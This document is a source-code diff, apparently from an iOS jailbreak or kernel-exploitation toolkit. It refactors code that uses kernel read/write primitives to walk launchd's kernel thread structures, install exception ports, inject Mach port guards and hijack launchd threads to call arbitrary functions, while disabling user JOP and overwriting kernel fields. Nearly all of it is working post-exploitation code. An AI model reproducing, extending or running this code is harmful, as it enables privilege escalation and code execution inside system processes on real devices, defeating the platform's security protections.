@@ -23,6 +23,7 @@
 #import <sys/stat.h>
 #import <sys/sysctl.h>
 #import <sys/types.h>
+#import <time.h>
 #import <unistd.h>
 
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
@@ -87,30 +88,27 @@ static const size_t kKPRSpillStride = 0x50; // 80 bytes = x19..x28
 static uint64_t gKPRROZoneStart = 0;
 static uint64_t gKPRROZoneEnd = 0;
 static BOOL gKPRUnsafeInstall = NO;
-static NSMutableArray<NSNumber *> *gKPRRetainedPorts = nil;
 
 typedef struct {
-    uint64_t __x[29];
-    uint64_t __fp;
-    uint64_t __lr;
-    uint64_t __sp;
-    uint64_t __pc;
-    uint32_t __cpsr;
-    uint32_t __flags;
-} KPRThreadState64;
+    mach_port_t port;
+    uint64_t task;
+    uint64_t thread;
+    uint64_t tro;
+    uint64_t actionsPtr;
+    pthread_mutex_t lock;
+    pthread_cond_t cond;
+    BOOL inUse;
+    BOOL serverRunning;
+    BOOL paused;
+    BOOL parked;
+    BOOL retired;
+    BOOL hasDeferredRestore;
+    KPRThreadState64 deferredOriginal;
+    uint64_t deferredDeadlineNs;
+} KPRPortSlot;
 
-typedef struct {
-    mach_msg_header_t Head;
-    uint64_t NDR;
-    uint32_t exception;
-    uint32_t codeCnt;
-    uint64_t codeFirst;
-    uint64_t codeSecond;
-    uint32_t flavor;
-    uint32_t old_stateCnt;
-    KPRThreadState64 threadState;
-    uint64_t padding[2];
-} KPRExcMsg;
+static KPRPortSlot gKPRPortSlots[32];
+static pthread_mutex_t gKPRSlotTableLock = PTHREAD_MUTEX_INITIALIZER;
 
 typedef struct __attribute__((packed)) {
     mach_msg_header_t Head;
@@ -132,33 +130,25 @@ _Static_assert(sizeof(KPRExcReply) == 0x13c, "exception reply size");
 _Static_assert(offsetof(KPRExcReply, threadState) == 0x2c, "reply state offset");
 
 typedef struct {
-    mach_port_t exPort;
-    uint64_t thread;
-    uint64_t tro;
-    uint64_t task;
-    KPRThreadState64 original;
-    BOOL haveOriginal;
-    KPRExcMsg pending;
-    BOOL havePending;
-    uint64_t originalGuardWord;
-    uint64_t guardBase;
-    BOOL serverAttached;
-} KPRSession;
-
-typedef struct {
     uint64_t thread;
     uint64_t tro;
     uint64_t optionsQ;
     uint64_t actionsPtr;
     uint32_t ctid;
     BOOL clean;
+    BOOL reusable;
 } KPRThreadCandidate;
 
 static void KPRLogLine(NSString *line) {
     [KPLog.shared appendFormat:@"[root] %@", line];
 }
 
-static uint64_t KPRFnAddr(const char *name) {
+void KPRSetROZoneBounds(uint64_t start, uint64_t end) {
+    gKPRROZoneStart = start;
+    gKPRROZoneEnd = end;
+}
+
+uint64_t KPRFnAddr(const char *name) {
     void *sym = dlsym(RTLD_DEFAULT, name);
     return ((uint64_t)(uintptr_t)sym) & 0x7fffffffffULL;
 }
@@ -167,11 +157,11 @@ static BOOL KPRIsFnVA(uint64_t v) {
     return v != 0 && v < 0x10000000000ULL;
 }
 
-static BOOL KPRIsPlausibleUserPtr(uint64_t v) {
+BOOL KPRIsPlausibleUserPtr(uint64_t v) {
     return v != 0 && v >= 0x10000ULL && v < 0x10000000000ULL;
 }
 
-static int32_t KPRRetInt32(uint64_t ret) {
+int32_t KPRRetInt32(uint64_t ret) {
     return (int32_t)(ret & 0xffffffffULL);
 }
 
@@ -191,12 +181,12 @@ static BOOL KPRRead64(uint64_t addr, uint64_t *out) {
     return krw_kreadbuf(addr, out, sizeof(uint64_t)) == KRWStatusOK;
 }
 
-static BOOL KPRRead32(uint64_t addr, uint32_t *out) {
+BOOL KPRRead32(uint64_t addr, uint32_t *out) {
     if (!out || !KPIsKernelPtr39(addr)) return NO;
     return krw_kreadbuf(addr, out, sizeof(uint32_t)) == KRWStatusOK;
 }
 
-static BOOL KPRReadBuf(uint64_t addr, void *out, size_t size) {
+BOOL KPRReadBuf(uint64_t addr, void *out, size_t size) {
     if (!out || size == 0 || !KPIsKernelPtr39(addr)) return NO;
     return krw_kreadbuf(addr, out, size) == KRWStatusOK;
 }
@@ -207,7 +197,7 @@ static uint64_t KPRReadPtr39(uint64_t addr) {
     return KPStripKernelPtr39(raw);
 }
 
-static uint64_t KPRReadKObjPtr(uint64_t addr) {
+uint64_t KPRReadKObjPtr(uint64_t addr) {
     uint64_t p = KPRReadPtr39(addr);
     return KPIsKernelPtr39(p) ? p : 0;
 }
@@ -316,54 +306,109 @@ static BOOL KPRWaitException(mach_port_t port, KPRExcMsg *exc, int timeoutMs) {
     return kr == KERN_SUCCESS;
 }
 
-static void KPRDeallocPort(mach_port_t port) {
+void KPRDeallocPort(mach_port_t port) {
     if (port != MACH_PORT_NULL && port != MACH_PORT_DEAD) {
         mach_port_deallocate(mach_task_self(), port);
     }
 }
 
-static void *KPRPortFailureServerMain(void *arg) {
-    mach_port_t port = (mach_port_t)(uintptr_t)arg;
+static KPRPortSlot *KPRFindOrAllocSlot(mach_port_t port) {
     if (!port) return NULL;
+    pthread_mutex_lock(&gKPRSlotTableLock);
+    KPRPortSlot *freeSlot = NULL;
+    for (size_t i = 0; i < sizeof(gKPRPortSlots) / sizeof(gKPRPortSlots[0]); i++) {
+        if (gKPRPortSlots[i].inUse && gKPRPortSlots[i].port == port) {
+            pthread_mutex_unlock(&gKPRSlotTableLock);
+            return &gKPRPortSlots[i];
+        }
+        if (!gKPRPortSlots[i].inUse && !freeSlot) {
+            freeSlot = &gKPRPortSlots[i];
+        }
+    }
+    if (freeSlot) {
+        memset(freeSlot, 0, sizeof(*freeSlot));
+        freeSlot->inUse = YES;
+        freeSlot->port = port;
+        pthread_mutex_init(&freeSlot->lock, NULL);
+        pthread_cond_init(&freeSlot->cond, NULL);
+    }
+    pthread_mutex_unlock(&gKPRSlotTableLock);
+    return freeSlot;
+}
+
+static KPRPortSlot *KPRFindReusableSlot(uint64_t task, uint64_t thread,
+                                        uint64_t tro, uint64_t actionsPtr) {
+    if (!task || !thread || !tro || !actionsPtr) return NULL;
+    pthread_mutex_lock(&gKPRSlotTableLock);
+    KPRPortSlot *found = NULL;
+    for (size_t i = 0; i < sizeof(gKPRPortSlots) / sizeof(gKPRPortSlots[0]); i++) {
+        KPRPortSlot *s = &gKPRPortSlots[i];
+        if (s->inUse && !s->retired && s->port &&
+            s->task == task && s->thread == thread &&
+            s->tro == tro && s->actionsPtr == actionsPtr) {
+            found = s;
+            break;
+        }
+    }
+    pthread_mutex_unlock(&gKPRSlotTableLock);
+    return found;
+}
+
+static void KPRSlotPause(KPRPortSlot *slot) {
+    if (!slot) return;
+    pthread_mutex_lock(&slot->lock);
+    slot->paused = YES;
+    slot->hasDeferredRestore = NO;
+    while (slot->serverRunning && !slot->parked) {
+        pthread_cond_wait(&slot->cond, &slot->lock);
+    }
+    pthread_mutex_unlock(&slot->lock);
+}
+
+static void KPRSlotRetire(mach_port_t port) {
+    if (!port) return;
+    KPRPortSlot *slot = KPRFindOrAllocSlot(port);
+    if (!slot) return;
+    pthread_mutex_lock(&slot->lock);
+    slot->retired = YES;
+    pthread_mutex_unlock(&slot->lock);
+}
+
+static void *KPRSlotServerMain(void *arg) {
+    KPRPortSlot *slot = (KPRPortSlot *)arg;
+    if (!slot || !slot->port) return NULL;
     for (;;) {
+        pthread_mutex_lock(&slot->lock);
+        while (slot->paused) {
+            slot->parked = YES;
+            pthread_cond_broadcast(&slot->cond);
+            pthread_cond_wait(&slot->cond, &slot->lock);
+        }
+        slot->parked = NO;
+        BOOL wantRestore = slot->hasDeferredRestore;
+        KPRThreadState64 restoreSt = slot->deferredOriginal;
+        uint64_t deadlineNs = slot->deferredDeadlineNs;
+        pthread_mutex_unlock(&slot->lock);
+
         KPRExcMsg exc;
         memset(&exc, 0, sizeof(exc));
         kern_return_t kr = mach_msg(&exc.Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
-                                    0x160, port, 1000, MACH_PORT_NULL);
+                                    0x160, slot->port, 100, MACH_PORT_NULL);
         if (kr == KERN_SUCCESS) {
-            KPRSendReply(&exc, NULL, (uint32_t)KERN_FAILURE);
-        }
-    }
-    return NULL;
-}
-
-typedef struct {
-    mach_port_t port;
-    KPRThreadState64 restoreState;
-    uint32_t waitMs;
-} KPRDeferredRestoreArgs;
-
-static void *KPRDeferredRestoreMain(void *arg) {
-    KPRDeferredRestoreArgs *ctx = (KPRDeferredRestoreArgs *)arg;
-    if (!ctx) return NULL;
-    mach_port_t port = ctx->port;
-    KPRThreadState64 original = ctx->restoreState;
-    uint32_t waitMs = ctx->waitMs;
-    free(ctx);
-
-    KPRExcMsg exc;
-    if (KPRWaitException(port, &exc, (int)waitMs)) {
-        KPRSendReply(&exc, &original, 0);
-        KPRLogLine([NSString stringWithFormat:
-            @"deferred restore replied original state on port=0x%x", port]);
-    }
-    for (;;) {
-        KPRExcMsg msg;
-        memset(&msg, 0, sizeof(msg));
-        kern_return_t kr = mach_msg(&msg.Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
-                                    0x160, port, 1000, MACH_PORT_NULL);
-        if (kr == KERN_SUCCESS) {
-            KPRSendReply(&msg, NULL, (uint32_t)KERN_FAILURE);
+            if (wantRestore && clock_gettime_nsec_np(CLOCK_UPTIME_RAW) <= deadlineNs) {
+                pthread_mutex_lock(&slot->lock);
+                slot->hasDeferredRestore = NO;
+                pthread_mutex_unlock(&slot->lock);
+                KPRSendReply(&exc, &restoreSt, 0);
+                KPRLogLine([NSString stringWithFormat:
+                    @"deferred restore replied original state on port=0x%x", slot->port]);
+            } else {
+                KPRSendReply(&exc, NULL, (uint32_t)KERN_FAILURE);
+            }
+        } else if (wantRestore && clock_gettime_nsec_np(CLOCK_UPTIME_RAW) > deadlineNs) {
+            pthread_mutex_lock(&slot->lock);
+            slot->hasDeferredRestore = NO;
+            pthread_mutex_unlock(&slot->lock);
         }
     }
     return NULL;
@@ -373,29 +418,34 @@ static void KPRStartPortServerOnce(mach_port_t port, BOOL deferred,
                                    const KPRThreadState64 *original,
                                    uint32_t deferredWaitMs) {
     if (!port) return;
-    if (!gKPRRetainedPorts) gKPRRetainedPorts = [NSMutableArray array];
-    @synchronized (gKPRRetainedPorts) {
-        if ([gKPRRetainedPorts containsObject:@(port)]) return;
-        [gKPRRetainedPorts addObject:@(port)];
-    }
+    KPRPortSlot *slot = KPRFindOrAllocSlot(port);
+    if (!slot) return;
+    pthread_mutex_lock(&slot->lock);
     if (deferred && original) {
-        KPRDeferredRestoreArgs *args = calloc(1, sizeof(*args));
-        if (args) {
-            args->port = port;
-            args->restoreState = *original;
-            args->waitMs = deferredWaitMs;
-            pthread_t th;
-            if (pthread_create(&th, NULL, KPRDeferredRestoreMain, args) == 0) {
-                pthread_detach(th);
-                return;
-            }
-            free(args);
-        }
+        slot->hasDeferredRestore = YES;
+        slot->deferredOriginal = *original;
+        slot->deferredDeadlineNs = clock_gettime_nsec_np(CLOCK_UPTIME_RAW) +
+                                   (uint64_t)deferredWaitMs * 1000000ULL;
+    } else {
+        slot->hasDeferredRestore = NO;
     }
-    pthread_t th;
-    if (pthread_create(&th, NULL, KPRPortFailureServerMain,
-                       (void *)(uintptr_t)port) == 0) {
-        pthread_detach(th);
+    slot->paused = NO;
+    BOOL needSpawn = !slot->serverRunning;
+    if (needSpawn) {
+        slot->serverRunning = YES;
+    }
+    pthread_cond_broadcast(&slot->cond);
+    pthread_mutex_unlock(&slot->lock);
+
+    if (needSpawn) {
+        pthread_t th;
+        if (pthread_create(&th, NULL, KPRSlotServerMain, slot) == 0) {
+            pthread_detach(th);
+        } else {
+            pthread_mutex_lock(&slot->lock);
+            slot->serverRunning = NO;
+            pthread_mutex_unlock(&slot->lock);
+        }
     }
 }
 
@@ -407,7 +457,7 @@ static void KPRSessionAttachServerOnce(KPRSession *s, BOOL deferred,
                            deferred ? &s->original : NULL, deferredWaitMs);
 }
 
-static uint64_t KPRThreadByPort(uint64_t selfTask, mach_port_t port) {
+uint64_t KPRThreadByPort(uint64_t selfTask, mach_port_t port) {
     if (!port || !KPIsKernelPtr39(selfTask)) return 0;
     uint64_t itkSpace = KPRReadKObjPtr(selfTask + kKPRTaskItkSpaceOff);
     if (!itkSpace) return 0;
@@ -423,7 +473,7 @@ static uint64_t KPRThreadByPort(uint64_t selfTask, mach_port_t port) {
     return KPRReadKObjPtr(obj + kKPRIPCPortKobjOff);
 }
 
-static uint64_t KPRTroForThread(uint64_t thread) {
+uint64_t KPRTroForThread(uint64_t thread) {
     if (!KPIsKernelPtr39(thread)) return 0;
     uint64_t tro = KPRReadKObjPtr(thread + kKPRThreadTroOff);
     if (!tro) return 0;
@@ -927,9 +977,74 @@ static BOOL KPRInjectGuard(KPRSession *s, NSMutableString *report) {
     return YES;
 }
 
-static BOOL KPRSessionStart(KPRSession *s, uint64_t thread, uint64_t tro,
-                            uint64_t task, uint64_t slide, uint64_t selfTask,
-                            NSMutableString *report, const char *tag) {
+typedef kern_return_t (*KPRBootstrapLookUpFn)(mach_port_t bp, const char *name, mach_port_t *sp);
+
+static void KPRNudgeLaunchdIPC(void) {
+    static KPRBootstrapLookUpFn lookupFn = NULL;
+    static dispatch_once_t onceToken;
+    dispatch_once(&onceToken, ^{
+        lookupFn = (KPRBootstrapLookUpFn)dlsym(RTLD_DEFAULT, "bootstrap_look_up");
+    });
+    mach_port_t bp = MACH_PORT_NULL;
+    if (lookupFn && task_get_special_port(mach_task_self(), TASK_BOOTSTRAP_PORT, &bp) == KERN_SUCCESS &&
+        bp != MACH_PORT_NULL) {
+        static const char * const kServices[] = {
+            "com.apple.cfprefsd.daemon",
+            "com.apple.system.notification_center",
+            "com.apple.logd",
+        };
+        for (size_t i = 0; i < sizeof(kServices) / sizeof(kServices[0]); i++) {
+            mach_port_t sp = MACH_PORT_NULL;
+            if (lookupFn(bp, kServices[i], &sp) == KERN_SUCCESS && sp != MACH_PORT_NULL) {
+                mach_port_deallocate(mach_task_self(), sp);
+            }
+        }
+        KPRDeallocPort(bp);
+    }
+}
+
+static void KPRDisarmPendingGuard(KPRSession *s, NSMutableString *report) {
+    if (!s || !s->thread) return;
+    // Clear thread->exc_os_reason (0x3b0) and code/subcode before restoring
+    // task_exc_guard so any late wakeup cleanly skips mach_port_guard_ast.
+    BOOL c0 = KPRWriteQwordExact(s->thread + kKPRThreadExcOSReasonOff, 0);
+    BOOL c1 = KPRWriteQwordExact(s->thread + kKPRThreadExcCodeOff, 0);
+    BOOL c2 = KPRWriteQwordExact(s->thread + kKPRThreadExcSubcodeOff, 0);
+    BOOL g0 = YES;
+    if (s->guardBase) {
+        g0 = KPRWriteQwordExact(s->guardBase, s->originalGuardWord);
+    }
+    [report appendFormat:@"  disarm pending guard: reason=%d/%d/%d guard=%d\n", c0, c1, c2, g0];
+}
+
+static BOOL KPRWaitGuardException(KPRSession *s, KPRExcMsg *excOut,
+                                  int totalTimeoutMs, BOOL nudgeLaunchd,
+                                  NSMutableString *report, const char *tag) {
+    int elapsed = 0;
+    const int stepMs = 400;
+    while (elapsed < totalTimeoutMs) {
+        if (nudgeLaunchd && elapsed > 0) {
+            KPRNudgeLaunchdIPC();
+        }
+        int chunk = (totalTimeoutMs - elapsed < stepMs) ? (totalTimeoutMs - elapsed) : stepMs;
+        if (KPRWaitException(s->exPort, excOut, chunk)) {
+            return YES;
+        }
+        elapsed += chunk;
+    }
+    // Final zero-timeout check before disarming.
+    if (KPRWaitException(s->exPort, excOut, 0)) {
+        return YES;
+    }
+    [report appendFormat:@"  [%s] guard exception timeout (%dms)\n", tag, totalTimeoutMs];
+    return NO;
+}
+
+static BOOL KPRSessionStartWithWait(KPRSession *s, uint64_t thread, uint64_t tro,
+                                    uint64_t task, uint64_t slide, uint64_t selfTask,
+                                    mach_port_t existingPort, int waitTimeoutMs,
+                                    BOOL nudgeLaunchd, NSMutableString *report,
+                                    const char *tag) {
     memset(s, 0, sizeof(*s));
     s->thread = thread;
     s->tro = tro;
@@ -943,32 +1058,57 @@ static BOOL KPRSessionStart(KPRSession *s, uint64_t thread, uint64_t tro,
         [report appendFormat:@"  [%s] disable_user_jop failed; aborting before guard\n", tag];
         return NO;
     }
-    s->exPort = KPRCreateExceptionPort();
-    if (!s->exPort) {
-        [report appendFormat:@"  [%s] exception port create failed\n", tag];
-        return NO;
-    }
 
-    BOOL unsafeInstall = NO;
-    BOOL installed = KPRInstallActions(selfTask, thread, tro, slide, s->exPort,
-                                       &unsafeInstall, report);
-    [report appendFormat:@"  [%s] install result=%d unsafe=%d exPort=0x%x\n",
-     tag, installed, unsafeInstall, s->exPort];
-    if (!installed) {
-        KPRSessionAttachServerOnce(s, NO, 0);
-        return NO;
+    if (existingPort != MACH_PORT_NULL) {
+        KPRPortSlot *slot = KPRFindOrAllocSlot(existingPort);
+        KPRSlotPause(slot);
+        KPRExcMsg stale;
+        while (KPRWaitException(existingPort, &stale, 0)) {
+            KPRSendReply(&stale, NULL, (uint32_t)KERN_FAILURE);
+        }
+        s->exPort = existingPort;
+        [report appendFormat:@"  [%s] reusing installed exPort=0x%x on thr=0x%llx\n",
+         tag, s->exPort, (unsigned long long)thread];
+    } else {
+        s->exPort = KPRCreateExceptionPort();
+        if (!s->exPort) {
+            [report appendFormat:@"  [%s] exception port create failed\n", tag];
+            return NO;
+        }
+        BOOL unsafeInstall = NO;
+        BOOL installed = KPRInstallActions(selfTask, thread, tro, slide, s->exPort,
+                                           &unsafeInstall, report);
+        [report appendFormat:@"  [%s] install result=%d unsafe=%d exPort=0x%x\n",
+         tag, installed, unsafeInstall, s->exPort];
+        if (!installed) {
+            KPRSlotRetire(s->exPort);
+            KPRSessionAttachServerOnce(s, NO, 0);
+            return NO;
+        }
+        uint64_t actPtr = KPRReadKObjPtr(tro + kKPRTROExcActionsOff);
+        KPRPortSlot *slot = KPRFindOrAllocSlot(s->exPort);
+        if (slot) {
+            pthread_mutex_lock(&slot->lock);
+            slot->task = task;
+            slot->thread = thread;
+            slot->tro = tro;
+            slot->actionsPtr = actPtr;
+            pthread_mutex_unlock(&slot->lock);
+        }
     }
 
     if (!KPRInjectGuard(s, report)) {
+        KPRSlotRetire(s->exPort);
         KPRSessionAttachServerOnce(s, NO, 0);
         return NO;
     }
 
-    [KPLog.shared appendFormat:@"[root] [%s] waiting first guard exception (10s timeout)...", tag];
+    [KPLog.shared appendFormat:@"[root] [%s] waiting first guard exception (%ds timeout)...",
+     tag, (waitTimeoutMs + 999) / 1000];
     KPRExcMsg exc;
-    if (!KPRWaitException(s->exPort, &exc, 10000)) {
-        [report appendFormat:@"  [%s] guard exception timeout\n", tag];
-        if (s->guardBase) KPRWriteQwordExact(s->guardBase, s->originalGuardWord);
+    if (!KPRWaitGuardException(s, &exc, waitTimeoutMs, nudgeLaunchd, report, tag)) {
+        KPRDisarmPendingGuard(s, report);
+        KPRSlotRetire(s->exPort);
         KPRSessionAttachServerOnce(s, NO, 0);
         return NO;
     }
@@ -977,7 +1117,8 @@ static BOOL KPRSessionStart(KPRSession *s, uint64_t thread, uint64_t tro,
          tag, exc.exception, (unsigned long long)exc.codeFirst,
          (unsigned long long)exc.codeSecond];
         KPRSendReply(&exc, NULL, (uint32_t)KERN_FAILURE);
-        if (s->guardBase) KPRWriteQwordExact(s->guardBase, s->originalGuardWord);
+        KPRDisarmPendingGuard(s, report);
+        KPRSlotRetire(s->exPort);
         KPRSessionAttachServerOnce(s, NO, 0);
         return NO;
     }
@@ -986,6 +1127,7 @@ static BOOL KPRSessionStart(KPRSession *s, uint64_t thread, uint64_t tro,
     s->haveOriginal = YES;
     s->pending = exc;
     s->havePending = YES;
+    s->active = YES;
     [report appendFormat:@"  [%s] session ready (guard held): exc=%u pc=0x%llx lr=0x%llx sp=0x%llx flags=0x%x\n",
      tag, exc.exception, (unsigned long long)exc.threadState.__pc,
      (unsigned long long)exc.threadState.__lr,
@@ -993,10 +1135,129 @@ static BOOL KPRSessionStart(KPRSession *s, uint64_t thread, uint64_t tro,
     return YES;
 }
 
-static BOOL KPRSessionCall(KPRSession *s, uint64_t fn, const uint64_t *args,
-                           int nargs, const uint64_t *data19, int ndata,
-                           int timeoutMs, uint64_t *retOut,
-                           NSMutableString *report, const char *label) {
+static BOOL KPRSessionStart(KPRSession *s, uint64_t thread, uint64_t tro,
+                            uint64_t task, uint64_t slide, uint64_t selfTask,
+                            NSMutableString *report, const char *tag) {
+    return KPRSessionStartWithWait(s, thread, tro, task, slide, selfTask,
+                                   MACH_PORT_NULL, 10000, NO, report, tag);
+}
+
+BOOL KPRLaunchdSessionStart(KPRSession *s, uint64_t launchdTask, uint64_t slide,
+                            uint64_t selfTask, NSMutableString *report,
+                            const char *tag, NSString * _Nullable *outVerdict,
+                            NSString * _Nullable *outSummary) {
+    memset(s, 0, sizeof(*s));
+    if (!launchdTask || !selfTask) {
+        if (outVerdict) *outVerdict = @"LAUNCHD_PROC_VALIDATION_FAIL";
+        if (outSummary) *outSummary = @"launchd validation failed";
+        return NO;
+    }
+
+    KPRThreadCandidate cands[16];
+    memset(cands, 0, sizeof(cands));
+    int nCands = 0;
+    KPRPortSlot *reuseSlots[16];
+    memset(reuseSlots, 0, sizeof(reuseSlots));
+
+    uint64_t listHead = launchdTask + kKPRTaskThreadsOff;
+    uint64_t firstThr = KPRReadKObjPtr(listHead);
+    uint64_t curThr = firstThr;
+    for (int i = 0; i < 16 && curThr && curThr != listHead; i++) {
+        if (!KPIsKernelPtr39(curThr)) break;
+        uint64_t tro = KPRTroForThread(curThr);
+        if (!tro) break;
+        uint64_t troTask = KPRReadKObjPtr(tro + kKPRTROTaskOff);
+        if (troTask != launchdTask) break;
+
+        KPRThreadCandidate c;
+        memset(&c, 0, sizeof(c));
+        c.thread = curThr;
+        c.tro = tro;
+        uint64_t optQ = 0;
+        if (!KPRRead64(curThr + kKPRThreadOptionsOff, &optQ)) break;
+        c.optionsQ = optQ;
+        KPRRead32(curThr + kKPRThreadCtIDOff, &c.ctid);
+        uint64_t rawAct = KPRReadKObjPtr(tro + kKPRTROExcActionsOff);
+        c.actionsPtr = rawAct;
+        BOOL slotsEmpty = YES;
+        if (rawAct) {
+            uint64_t p1 = 0, p12 = 0;
+            BOOL r1 = KPRRead64(rawAct + 1 * 0x20, &p1);
+            BOOL r12 = KPRRead64(rawAct + 12 * 0x20, &p12);
+            slotsEmpty = r1 && r12 && p1 == 0 && p12 == 0;
+        }
+        KPRPortSlot *reusable = KPRFindReusableSlot(launchdTask, curThr, tro, rawAct);
+        c.reusable = (reusable != NULL) && !(optQ & kKPRTHInMachException) && c.ctid != 0;
+        c.clean = slotsEmpty && !(optQ & kKPRTHInMachException) && c.ctid != 0;
+        [report appendFormat:@"  launchd thr[%d]=0x%llx tro=0x%llx ctid=%u opt=0x%llx act=0x%llx clean=%d reuse=%d\n",
+         i, (unsigned long long)curThr, (unsigned long long)tro,
+         c.ctid, (unsigned long long)optQ,
+         (unsigned long long)c.actionsPtr, c.clean, c.reusable];
+        if (nCands < 16) {
+            reuseSlots[nCands] = reusable;
+            cands[nCands++] = c;
+        }
+
+        uint64_t nextThr = KPRReadKObjPtr(curThr + kKPRThreadTaskChainOff);
+        if (!nextThr || nextThr == curThr || nextThr == listHead || nextThr == firstThr) break;
+        curThr = nextThr;
+    }
+
+    // Phase 1: try any previously installed, non-retired launchd exception slot.
+    for (int i = 0; i < nCands; i++) {
+        if (!cands[i].reusable || !reuseSlots[i]) continue;
+        [report appendFormat:@"launchd reusing thread[%d]=0x%llx tro=0x%llx exPort=0x%x\n",
+         i, (unsigned long long)cands[i].thread, (unsigned long long)cands[i].tro,
+         reuseSlots[i]->port];
+        if (KPRSessionStartWithWait(s, cands[i].thread, cands[i].tro, launchdTask,
+                                    slide, selfTask, reuseSlots[i]->port,
+                                    5000, YES, report, tag)) {
+            return YES;
+        }
+    }
+
+    // Phase 2: build ordered list of clean candidates (active opt first, thr[0] last).
+    int order[16];
+    int nOrder = 0;
+    for (int i = 1; i < nCands; i++) {
+        if (cands[i].clean && !(cands[i].optionsQ & 0x1000000ULL)) order[nOrder++] = i;
+    }
+    for (int i = 1; i < nCands; i++) {
+        if (cands[i].clean && (cands[i].optionsQ & 0x1000000ULL)) order[nOrder++] = i;
+    }
+    if (nCands > 0 && cands[0].clean) {
+        order[nOrder++] = 0;
+    }
+
+    if (nOrder == 0) {
+        if (outVerdict) *outVerdict = @"NO_CLEAN_LAUNCHD_THREAD";
+        if (outSummary) *outSummary = @"No clean launchd thread available";
+        return NO;
+    }
+
+    int maxTry = nOrder < 4 ? nOrder : 4;
+    for (int attempt = 0; attempt < maxTry; attempt++) {
+        if (gKPRUnsafeInstall) break;
+        int idx = order[attempt];
+        [report appendFormat:@"launchd trying clean thread[%d]=0x%llx tro=0x%llx (attempt %d/%d)\n",
+         idx, (unsigned long long)cands[idx].thread,
+         (unsigned long long)cands[idx].tro, attempt + 1, maxTry];
+        if (KPRSessionStartWithWait(s, cands[idx].thread, cands[idx].tro, launchdTask,
+                                    slide, selfTask, MACH_PORT_NULL,
+                                    5000, YES, report, tag)) {
+            return YES;
+        }
+    }
+
+    if (outVerdict) *outVerdict = @"LAUNCHD_SESSION_START_FAIL";
+    if (outSummary) *outSummary = @"launchd session start failed";
+    return NO;
+}
+
+BOOL KPRSessionCall(KPRSession *s, uint64_t fn, const uint64_t *args,
+                    int nargs, const uint64_t *data19, int ndata,
+                    int timeoutMs, uint64_t *retOut,
+                    NSMutableString *report, const char *label) {
     if (retOut) *retOut = 0;
     if (!s || !s->exPort || !KPRIsFnVA(fn)) return NO;
     if (!s->havePending) {
@@ -1046,15 +1307,17 @@ static BOOL KPRSessionCall(KPRSession *s, uint64_t fn, const uint64_t *args,
     return YES;
 }
 
-static BOOL KPRSessionStop(KPRSession *s, NSMutableString *report, const char *tag) {
+BOOL KPRSessionStop(KPRSession *s, NSMutableString *report, const char *tag) {
     if (!s || !s->exPort) return NO;
+    s->active = NO;
     if (!s->havePending) {
         if (KPRWaitException(s->exPort, &s->pending, 5000)) {
             s->havePending = YES;
         }
     }
     if (!s->havePending) {
-        if (s->guardBase) KPRWriteQwordExact(s->guardBase, s->originalGuardWord);
+        KPRDisarmPendingGuard(s, report);
+        KPRSlotRetire(s->exPort);
         if (s->haveOriginal) {
             KPRSessionAttachServerOnce(s, YES, 60000);
         } else {
@@ -1081,6 +1344,7 @@ static BOOL KPRSessionStop(KPRSession *s, NSMutableString *report, const char *t
             [report appendFormat:@"  [%s] restore repeat exception=%u pc=0x%llx; declining to chain\n",
              tag, rep.exception, (unsigned long long)rep.threadState.__pc];
             KPRSendReply(&rep, NULL, (uint32_t)KERN_FAILURE);
+            KPRSlotRetire(s->exPort);
             restoreOK = NO;
         } else {
             restoreOK = sent;
@@ -1088,6 +1352,7 @@ static BOOL KPRSessionStop(KPRSession *s, NSMutableString *report, const char *t
     } else {
         KPRSendReply(&s->pending, NULL, (uint32_t)KERN_FAILURE);
         s->havePending = NO;
+        KPRSlotRetire(s->exPort);
         restoreOK = NO;
     }
     [report appendFormat:@"  [%s] restore clean=%d guardRestored=%d pc=0x%llx\n",
@@ -1106,7 +1371,7 @@ static void *KPRSpinThreadMain(void *arg) {
     return NULL;
 }
 
-static uint64_t KPRLocalSharedCacheSlide(void) {
+uint64_t KPRLocalSharedCacheSlide(void) {
     void *sym = dlsym(RTLD_DEFAULT, "getpid");
     uint64_t target = ((uint64_t)(uintptr_t)sym) & 0x7fffffffffULL;
     if (!target) return 0;
@@ -1134,7 +1399,7 @@ static uint64_t KPRLocalSharedCacheSlide(void) {
     return 0;
 }
 
-static uint64_t KPRTargetFn(uint64_t localFn, int64_t adjust) {
+uint64_t KPRTargetFn(uint64_t localFn, int64_t adjust) {
     if (!localFn) return 0;
     uint64_t v = (uint64_t)((int64_t)localFn + adjust) & 0x7fffffffffULL;
     return v;
@@ -1383,67 +1648,9 @@ static uint64_t KPRTargetFn(uint64_t localFn, int64_t adjust) {
                      (unsigned long long)launchdProc, (unsigned long long)launchdTask,
                      lPrTask == launchdTask ? @"YES" : @"NO", lPid, lCredUid];
 
-                    // Select a thread without pre-existing per-thread actions on
-                    // BAD_ACCESS/GUARD and not currently in a Mach exception.
-                    KPRThreadCandidate cands[8];
-                    memset(cands, 0, sizeof(cands));
-                    int nCands = 0;
-                    uint64_t listHead = launchdTask + kKPRTaskThreadsOff;
-                    uint64_t firstThr = launchdTask ? KPRReadKObjPtr(listHead) : 0;
-                    uint64_t curThr = firstThr;
-                    for (int i = 0; i < 8 && curThr && curThr != listHead; i++) {
-                        if (!KPIsKernelPtr39(curThr)) break;
-                        uint64_t tro = KPRTroForThread(curThr);
-                        if (!tro) break;
-                        uint64_t troTask = KPRReadKObjPtr(tro + kKPRTROTaskOff);
-                        if (troTask != launchdTask) break;
-
-                        KPRThreadCandidate c;
-                        memset(&c, 0, sizeof(c));
-                        c.thread = curThr;
-                        c.tro = tro;
-                        uint64_t optQ = 0, actPtr = 0;
-                        if (!KPRRead64(curThr + kKPRThreadOptionsOff, &optQ)) break;
-                        c.optionsQ = optQ;
-                        KPRRead32(curThr + kKPRThreadCtIDOff, &c.ctid);
-                        uint64_t rawAct = KPRReadKObjPtr(tro + kKPRTROExcActionsOff);
-                        c.actionsPtr = rawAct;
-                        BOOL slotsEmpty = YES;
-                        if (rawAct) {
-                            uint64_t p1 = 0, p12 = 0;
-                            BOOL r1 = KPRRead64(rawAct + 1 * 0x20, &p1);
-                            BOOL r12 = KPRRead64(rawAct + 12 * 0x20, &p12);
-                            slotsEmpty = r1 && r12 && p1 == 0 && p12 == 0;
-                        }
-                        c.clean = slotsEmpty && !(optQ & kKPRTHInMachException) && c.ctid != 0;
-                        [report appendFormat:@"  launchd thr[%d]=0x%llx tro=0x%llx ctid=%u opt=0x%llx act=0x%llx clean=%d\n",
